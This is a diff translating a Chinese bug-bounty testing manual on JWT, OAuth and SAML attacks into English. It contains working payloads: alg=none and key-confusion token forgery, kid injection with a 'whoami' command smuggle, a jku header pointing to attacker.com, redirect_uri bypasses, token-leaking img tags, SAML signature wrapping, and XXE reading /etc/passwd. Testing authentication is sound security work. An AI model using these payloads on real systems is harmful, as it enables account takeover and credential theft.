@@ -1,178 +1,178 @@
-> 结构：上半原有是主线（JWT / OAuth / SAML）；下半补充按 api-auth / jwt-oauth / oidc / saml 加深。标题搜即可。
+> Structure: the upper half is the original main line (JWT / OAuth / SAML); the lower half is the supplement, deepened along api-auth / jwt-oauth / oidc / saml. Search by title.
 >
-> 跨域读 token：SRC 不挖 CORS，**勿开** `cors-test.md`。有跨站写走 `csrf-test.md`，有越权读走 `idor-test.md`。
+> Cross-origin token read: SRC does not hunt CORS, **do not open** `cors-test.md`. For cross-site writes go to `csrf-test.md`, for unauthorized reads go to `idor-test.md`.
 
-## 一、原有知识库
+## I. Original Knowledge Base
 
-# OAuth/JWT/SAML 安全测试手册
+# OAuth/JWT/SAML Security Test Manual
 
-## 一、JWT 测试
+## I. JWT Testing
 
-### 1.1 算法混淆攻击
+### 1.1 Algorithm Confusion Attack
 
 ```python
 import jwt
 import base64
 
-# 原始 JWT
+# Original JWT
 token = "eyJhbGciOiJSUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VyIjoiYWRtaW4ifQ.signature"
 
-# 攻击 1: alg=none（去除签名）
+# Attack 1: alg=none (strip the signature)
 header = {"alg": "none", "typ": "JWT"}
 payload = {"user": "admin"}
 fake_token = base64.urlsafe_b64encode(json.dumps(header).encode()).decode().rstrip('=') + '.' + \
              base64.urlsafe_b64encode(json.dumps(payload).encode()).decode().rstrip('=') + '.'
 
-# 攻击 2: RS256 → HS256（用公钥作为 HMAC 密钥）
-# 1. 获取公钥（从 /jwks.json 或证书）
-# 2. 用公钥作为 HS256 的密钥签名
+# Attack 2: RS256 → HS256 (use the public key as the HMAC secret)
+# 1. Obtain the public key (from /jwks.json or a certificate)
+# 2. Sign using the public key as the HS256 secret
 public_key = open('public.pem', 'rb').read()
 fake_token = jwt.encode({"user": "admin"}, public_key, algorithm='HS256')
 ```
 
-### 1.2 密钥爆破
+### 1.2 Secret Brute Force
 
 ```bash
-# jwt_tool 爆破
+# jwt_tool brute force
 python3 jwt_tool.py <JWT> -C -d wordlist.txt
 
-# hashcat 爆破
+# hashcat brute force
 hashcat -a 0 -m 16500 jwt.txt wordlist.txt
 
 # John the Ripper
 john --wordlist=wordlist.txt --format=HMAC-SHA256 jwt.txt
 ```
 
-### 1.3 kid 注入
+### 1.3 kid Injection
 
 ```python
-# kid (Key ID) 参数可能存在注入
-# SQL 注入
+# the kid (Key ID) parameter may be injectable
+# SQL injection
 header = {
     "alg": "HS256",
     "kid": "1' UNION SELECT 'secret'--"
 }
 
-# 路径遍历
+# path traversal
 header = {
     "alg": "HS256",
-    "kid": "../../../../../../dev/null"  # 空文件作为密钥
+    "kid": "../../../../../../dev/null"  # empty file as the key
 }
 
-# 命令注入
+# command injection
 header = {
     "alg": "HS256",
     "kid": "key.txt; whoami"
 }
 ```
 
-### 1.4 jku/x5u 头部篡改
+### 1.4 jku/x5u Header Tampering
 
 ```python
-# jku: JWK Set URL（指向攻击者服务器）
+# jku: JWK Set URL (points at the attacker's server)
 header = {
     "alg": "RS256",
     "jku": "https://attacker.com/jwks.json",
     "kid": "attacker-key"
 }
 
-# 攻击者服务器上的 jwks.json
+# jwks.json on the attacker's server
 {
   "keys": [
     {
       "kty": "RSA",
       "kid": "attacker-key",
       "use": "sig",
-      "n": "...",  # 攻击者的公钥
+      "n": "...",  # the attacker's public key
       "e": "AQAB"
     }
   ]
 }
 
-# 用攻击者私钥签名 JWT
+# Sign the JWT with the attacker's private key
 ```
 
-### 1.5 exp 过期时间篡改
+### 1.5 exp Expiration Time Tampering
 
 ```python
 import jwt
 import time
 
-# 修改 exp 为未来时间
+# Modify exp to a future time
 payload = {
     "user": "admin",
-    "exp": int(time.time()) + 86400 * 365  # 1年后过期
+    "exp": int(time.time()) + 86400 * 365  # expires in 1 year
 }
 
-# 如果服务端不验证签名，直接修改 payload
+# If the server does not verify the signature, modify the payload directly
 ```
 
-### 1.6 签名剥离
+### 1.6 Signature Stripping
 
 ```bash
-# 去除签名部分，只保留 header.payload.
-# 部分实现可能不检查签名是否存在
+# Strip the signature part, keep only header.payload.
+# Some implementations do not check whether a signature exists
 
-# 原始: eyJhbGci...header.eyJ1c2Vy...payload.c2lnbmF0dXJl...signature
-# 修改: eyJhbGci...header.eyJ1c2Vy...payload.
+# Original: eyJhbGci...header.eyJ1c2Vy...payload.c2lnbmF0dXJl...signature
+# Modified: eyJhbGci...header.eyJ1c2Vy...payload.
 ```
 
 ---
 
-## 二、OAuth 2.0 测试
+## II. OAuth 2.0 Testing
 
-### 2.1 redirect_uri 绕过
+### 2.1 redirect_uri Bypass
 
 ```bash
-# 原始授权 URL
+# Original authorization URL
 https://oauth.target.com/authorize?
   client_id=CLIENT_ID&
   redirect_uri=https://target.com/callback&
   response_type=code&
   scope=read
 
-# 绕过方法 1: 子目录
+# Bypass method 1: subdirectory
 redirect_uri=https://target.com/callback/../../attacker.com
 
-# 绕过方法 2: 子域名
+# Bypass method 2: subdomain
 redirect_uri=https://attacker.target.com/callback
 
-# 绕过方法 3: 参数污染
+# Bypass method 3: parameter pollution
 redirect_uri=https://target.com/callback?next=https://attacker.com
 
-# 绕过方法 4: 开放重定向链
+# Bypass method 4: open redirect chain
 redirect_uri=https://target.com/redirect?url=https://attacker.com
 
-# 绕过方法 5: 域名混淆
+# Bypass method 5: domain confusion
 redirect_uri=https://target.com.attacker.com
 redirect_uri=https://target.com@attacker.com
 redirect_uri=https://target.com%2eattacker.com
 
-# 绕过方法 6: 协议混淆
+# Bypass method 6: protocol confusion
 redirect_uri=javascript:alert(document.domain)
 redirect_uri=data:text/html,<script>alert(1)</script>
 ```
 
-### 2.2 state 参数测试
+### 2.2 state Parameter Testing
 
 ```bash
-# 测试 1: state 参数缺失
-# 去掉 state 参数，观察是否仍能完成授权 → CSRF 风险
+# Test 1: state parameter missing
+# Remove the state parameter and see whether authorization still completes → CSRF risk
 
-# 测试 2: state 可预测
-# 多次授权，观察 state 是否有规律（递增、时间戳等）
+# Test 2: state is predictable
+# Authorize several times and observe whether state follows a pattern (incrementing, timestamp, etc.)
 
-# 测试 3: state 重放
-# 使用已用过的 state 再次授权
+# Test 3: state replay
+# Authorize again with a state value that was already used
 ```
 
-### 2.3 授权码重放
+### 2.3 Authorization Code Replay
 
 ```bash
-# 1. 完成一次授权，获取 code
-# 2. 用 code 换取 access_token
-# 3. 再次用同一 code 换取 token
-# 如果成功 → 授权码可重放
+# 1. Complete one authorization, obtain the code
+# 2. Exchange the code for an access_token
+# 3. Exchange the same code for a token again
+# If it succeeds → the authorization code is replayable
 
 curl -X POST "https://oauth.target.com/token" \
   -d "grant_type=authorization_code" \
@@ -182,11 +182,11 @@ curl -X POST "https://oauth.target.com/token" \
   -d "redirect_uri=https://target.com/callback"
 ```
 
-### 2.4 scope 提升
+### 2.4 scope Escalation
 
 ```bash
-# 请求时 scope=read
-# 授权后修改 code 换 token 时的 scope
+# scope=read at request time
+# The scope used when exchanging the code for a token after authorization
 
 curl -X POST "https://oauth.target.com/token" \
   -d "grant_type=authorization_code" \
@@ -194,59 +194,59 @@ curl -X POST "https://oauth.target.com/token" \
   -d "client_id=CLIENT_ID" \
   -d "client_secret=CLIENT_SECRET" \
   -d "redirect_uri=https://target.com/callback" \
-  -d "scope=read write admin"  # 提升权限
+  -d "scope=read write admin"  # escalate privileges
 ```
 
-### 2.5 隐式授权流 token 泄露
+### 2.5 Implicit Flow Token Leakage
 
 ```bash
-# Implicit Flow 直接在 URL fragment 返回 token
+# Implicit Flow returns the token directly in the URL fragment
 https://target.com/callback#access_token=TOKEN&token_type=Bearer
 
-# 风险:
-# 1. Referer 泄露（访问外部链接时）
-# 2. 浏览器历史记录
-# 3. 日志记录
+# Risks:
+# 1. Referer leakage (when following an external link)
+# 2. Browser history
+# 3. Log records
 
-# 测试: 在回调页面插入外部资源
+# Test: insert an external resource on the callback page
 <img src="https://attacker.com/log">
-# 检查 attacker.com 日志是否收到 Referer 含 token
+# Check whether the attacker.com log receives a Referer containing the token
 ```
 
-### 2.6 PKCE 缺失测试
+### 2.6 PKCE Missing Test
 
 ```bash
-# PKCE (Proof Key for Code Exchange) 用于防止授权码拦截
+# PKCE (Proof Key for Code Exchange) prevents authorization code interception
 
-# 测试: 不发送 code_challenge 和 code_verifier
-# 1. 授权时不带 code_challenge
-# 2. 换 token 时不带 code_verifier
-# 如果仍能成功 → 未强制 PKCE
+# Test: send neither code_challenge nor code_verifier
+# 1. Authorize without code_challenge
+# 2. Exchange the token without code_verifier
+# If it still succeeds → PKCE is not enforced
 ```
 
-### 2.7 client_secret 泄露
+### 2.7 client_secret Leakage
 
 ```bash
-# 检查 JS 源码
+# Check the JS source
 grep -r "client_secret" *.js
 grep -r "clientSecret" *.js
 
-# 检查移动端 APK
+# Check the mobile APK
 apktool d app.apk
 grep -r "client_secret" app/
 
-# 检查 Git 历史
+# Check the Git history
 git log -p | grep -i "client_secret"
 ```
 
 ---
 
-## 三、SAML 测试
+## III. SAML Testing
 
-### 3.1 签名绕过（XML 签名包装攻击）
+### 3.1 Signature Bypass (XML Signature Wrapping Attack)
 
 ```xml
-<!-- 原始 SAML Response -->
+<!-- Original SAML Response -->
 <samlp:Response>
   <Assertion ID="original">
     <Subject>
@@ -256,7 +256,7 @@ git log -p | grep -i "client_secret"
   </Assertion>
 </samlp:Response>
 
-<!-- 攻击: 插入恶意 Assertion -->
+<!-- Attack: insert a malicious Assertion -->
 <samlp:Response>
   <Assertion ID="evil">
     <Subject>
@@ -271,28 +271,28 @@ git log -p | grep -i "client_secret"
   </Assertion>
 </samlp:Response>
 
-<!-- 如果应用读取第一个 Assertion 但验证第二个签名 → 绕过 -->
+<!-- If the application reads the first Assertion but validates the second signature → bypass -->
 ```
 
-### 3.2 断言篡改
+### 3.2 Assertion Tampering
 
 ```xml
-<!-- 修改 NameID -->
+<!-- Modify NameID -->
 <NameID>admin@example.com</NameID>
 
-<!-- 修改属性 -->
+<!-- Modify the attribute -->
 <Attribute Name="role">
   <AttributeValue>admin</AttributeValue>
 </Attribute>
 
-<!-- 修改过期时间 -->
+<!-- Modify the expiration time -->
 <Conditions NotBefore="2020-01-01" NotOnOrAfter="2030-01-01">
 ```
 
-### 3.3 XXE 注入
+### 3.3 XXE Injection
 
 ```xml
-<!-- SAML 请求中注入 XXE -->
+<!-- Inject XXE into the SAML request -->
 <?xml version="1.0"?>
 <!DOCTYPE foo [
   <!ENTITY xxe SYSTEM "file:///etc/passwd">
@@ -302,37 +302,37 @@ git log -p | grep -i "client_secret"
 </samlp:AuthnRequest>
 ```
 
-### 3.4 注释注入截断
+### 3.4 Comment Injection Truncation
 
 ```xml
-<!-- 利用 XML 注释截断签名验证 -->
+<!-- Use an XML comment to truncate signature validation -->
 <NameID>victim@example.com<!--</NameID>
 <NameID>attacker@example.com</NameID>-->
 ```
 
 ---
 
-## 四、测试工具
+## IV. Testing Tools
 
 ### jwt_tool
 
 ```bash
-# 安装
+# Install
 git clone https://github.com/ticarpi/jwt_tool
 cd jwt_tool
 python3 jwt_tool.py -h
 
-# 扫描所有漏洞
+# Scan for all vulnerabilities
 python3 jwt_tool.py <JWT> -M at
 
-# 爆破密钥
+# Brute force the secret
 python3 jwt_tool.py <JWT> -C -d wordlist.txt
 
-# 篡改 payload
+# Tamper with the payload
 python3 jwt_tool.py <JWT> -T
 ```
 
-### Burp 插件
+### Burp Extensions
 
 ```
 - JSON Web Tokens (JWT4B)
@@ -340,22 +340,22 @@ python3 jwt_tool.py <JWT> -T
 - OAuth Scanner
 ```
 
-### Python 脚本示例
+### Python Script Example
 
 ```python
 import requests
 import jwt
 
-# JWT 测试
+# JWT test
 def test_jwt_none_alg(token):
-    """测试 alg=none 攻击"""
+    """Test the alg=none attack"""
     header, payload, sig = token.split('.')
     
-    # 解码 payload
+    # Decode the payload
     import base64, json
     payload_data = json.loads(base64.urlsafe_b64decode(payload + '=='))
     
-    # 构造 alg=none token
+    # Build the alg=none token
     new_header = base64.urlsafe_b64encode(
         json.dumps({"alg": "none", "typ": "JWT"}).encode()
     ).decode().rstrip('=')
@@ -365,26 +365,26 @@ def test_jwt_none_alg(token):
     
     fake_token = f"{new_header}.{new_payload}."
     
-    # 测试
+    # Test
     r = requests.get("https://target.com/api/me",
                      headers={"Authorization": f"Bearer {fake_token}"})
     return r.status_code == 200
 
-# OAuth redirect_uri 测试
+# OAuth redirect_uri test
 def test_redirect_uri_bypass(auth_url, payloads):
-    """测试 redirect_uri 绕过"""
+    """Test redirect_uri bypass"""
     for payload in payloads:
         test_url = auth_url.replace(
             "redirect_uri=https://target.com/callback",
             f"redirect_uri={payload}"
         )
-        print(f"测试: {payload}")
-        # 手动访问 test_url 观察是否跳转到攻击者域名
+        print(f"Test: {payload}")
+        # Visit test_url manually and observe whether it redirects to the attacker's domain
 ```
 
 ---
 
-## 二、补充：api-auth-and-jwt-abuse
+## II. Supplement: api-auth-and-jwt-abuse
 
 ### api-auth-and-jwt-abuse
 
@@ -455,11 +455,11 @@ Path case / slash variants
 - For default credential and brute-force planning: [authentication bypass](authbypass-test.md)
 - For full JWT and OAuth depth: [jwt oauth token attacks](oauth-jwt-test.md)
 - For OAuth or OIDC configuration flaws in browser and SSO flows: [oauth oidc misconfiguration](oauth-jwt-test.md)
-- 跨域读 token：SRC 不挖 CORS，**勿开** `cors-test.md`。有跨站写走 `csrf-test.md`，有越权读走 `idor-test.md`
+- Cross-origin token read: SRC does not hunt CORS, **do not open** `cors-test.md`. For cross-site writes go to `csrf-test.md`, for unauthorized reads go to `idor-test.md`
 
 ---
 
-## 补充：jwt-oauth-token-attacks
+## Supplement: jwt-oauth-token-attacks
 
 ### jwt-oauth-token-attacks
 
@@ -727,7 +727,7 @@ CDN logs
 □ If HS256: brute force with hashcat/rockyou
 □ Check kid parameter → try SQL injection + path traversal
 □ Check jku/x5u header → redirect to attacker JWKS
-□ 用户给的会话禁止调 logout，不测「退出后会话还在」。自己注册/匿名建的测试号可以测退出后票是否失效
+□ Sessions supplied by the user: do not call logout, do not test "the session is still alive after logout". Test accounts you registered or created anonymously may be used to test whether the ticket is invalidated after logout
 □ Test expired token acceptance (exp claim)
 □ Check for token in GET params (log leakage) vs header
 ```
@@ -750,7 +750,7 @@ CDN logs
 
 ---
 
-## 补充：oauth-oidc-misconfiguration
+## Supplement: oauth-oidc-misconfiguration
 
 ### oauth-oidc-misconfiguration
 
@@ -782,20 +782,20 @@ For token cryptography and JWT header abuse, also load:
 
 ## 3. QUICK TRIAGE
 
-1. Map the full flow: authorize, callback, token exchange。用户给的会话不要测登出。
+1. Map the full flow: authorize, callback, token exchange. Do not test logout on sessions supplied by the user.
 2. Replay callback flows with altered `state`, `nonce`, and `redirect_uri`.
 3. Compare SPA, mobile, and web clients for weaker validation.
 4. Check whether one provider account can be rebound to another local account.
 
 ## 4. RELATED ROUTES
 
-- 跨域读 token：SRC 不挖 CORS，**勿开** `cors-test.md`。有跨站写走 `csrf-test.md`，有越权读走 `idor-test.md`
+- Cross-origin token read: SRC does not hunt CORS, **do not open** `cors-test.md`. For cross-site writes go to `csrf-test.md`, for unauthorized reads go to `idor-test.md`
 - XML federation or enterprise SSO: [saml sso assertion attacks](oauth-jwt-test.md)
 - CSRF-heavy login or binding bugs: [csrf cross site request forgery](csrf-test.md)
 
 ---
 
-## 补充：saml-sso-assertion-attacks
+## Supplement: saml-sso-assertion-attacks
 
 ### saml-sso-assertion-attacks
 
